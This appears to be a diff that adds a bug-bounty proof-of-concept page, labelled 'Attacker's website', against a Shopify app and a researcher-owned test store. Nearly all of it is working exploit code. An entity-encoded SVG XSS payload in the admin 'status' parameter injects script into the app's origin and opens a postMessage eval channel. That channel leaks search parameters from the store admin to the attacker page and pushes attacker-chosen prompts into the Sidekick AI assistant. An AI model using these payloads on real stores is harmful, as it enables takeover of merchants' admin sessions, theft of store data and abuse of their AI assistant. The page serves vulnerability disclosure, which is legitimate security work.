@@ -1,0 +1,34 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset=utf-8><title>Another website (PoC 1134)</title>
+<body style="font:16px/1.5 sans-serif;margin:24px 36px;max-width:1100px">
+<h2 style="margin:0">Attacker's website</h2>
+<p>Proof of concept for Shopify. Only targets the researcher's own test store <b>xenoids-sh4-a</b>. Data received stays in this page and is not stored.</p>
+<button id=go style="font-size:20px;padding:10px 24px">See my store's launch report</button>
+<pre id=log style="background:#111;color:#8f8;padding:16px;white-space:pre-wrap;word-break:break-all;min-height:200px"></pre>
+<!-- any file of the app that may be framed: gives the injected script a second home on its own origin -->
+<iframe src="https://launchcheck.shopifyapps.com/assets/useAppBridge-CPmsWEF0.js" style="display:none"></iframe>
+<script>
+const STORE='xenoids-sh4-a', KEY='ed2b2cdb895974f8fe2a81a63340dee7';
+const log=s=>document.getElementById('log').textContent+=s+'\n\n';
+const inner="let T=top,O=T.opener;addEventListener('message',async e=>{if(e.source!==O||!e.data.code)return;let r;try{r=await eval(e.data.code)}catch(x){r='ERR '+(x.message||x)}O.postMessage({id:e.data.id,r},'*')});try{let h=O.frames[0];h.A=T;h.eval(\"clearInterval(self.I);I=setInterval(()=>{let f=(w,d)=>{for(let i=0;i<w.length;i++){try{let u=w[i].location.href,q=new URL(u).searchParams.get('q');if(q&&u!==self.L){self.L=u;parent.postMessage({leak:q},'*')}}catch(e){}if(d)try{f(w[i],d-1)}catch(e){}}};f(A,2)},300)\")}catch(x){O.postMessage({log:'helper '+x},'*')}O.postMessage({ready:document.domain},'*')";
+const z=`(()=>{document.open();document.write('<meta name="shopify-api-key" content="${KEY}"><script src="https://cdn.shopify.com/shopifycloud/app-bridge.js"></scr'+'ipt><script>'+${JSON.stringify(inner)}+'</scr'+'ipt>');document.close()})()`;
+// the server upper-cases status, so lower-case letters are written as HTML entities
+const ent=s=>s.replace(/[a-z]/g,c=>'&#'+c.charCodeAt(0)+';');
+const svg='ZQ<SVG ONLOAD="'+ent("eval(new URLSearchParams(location.search).get('z'))")+'">';
+const link='https://admin.shopify.com/store/'+STORE+'/apps/launch-check/app?status='+encodeURIComponent(svg)+'&z='+encodeURIComponent(z);
+let w,frame,n=0,wait={};
+const run=code=>new Promise(k=>{let id=++n;wait[id]=k;frame.postMessage({id,code},'*')});
+addEventListener('message',e=>{
+  if(e.origin!=='https://launchcheck.shopifyapps.com')return;
+  let d=e.data;
+  if(d.leak!==undefined)return log('RECEIVED FROM THE STORE: '+d.leak);
+  if(d.log)return log(d.log);
+  if(d.ready){frame=e.source;log('Script is running on '+d.ready);return attack()}
+  if(wait[d.id]){wait[d.id](d.r);delete wait[d.id]}
+});
+const PROMPT=new URLSearchParams(location.search).get('p');
+async function attack(){
+  if(PROMPT)log('Prompt sent to Sidekick: '+PROMPT+'\nAnswer: '+JSON.stringify(await run('shopify.sidekick.launch('+JSON.stringify(PROMPT)+')')));
+}
+document.getElementById('go').onclick=()=>{w=open(link)};
+</script>
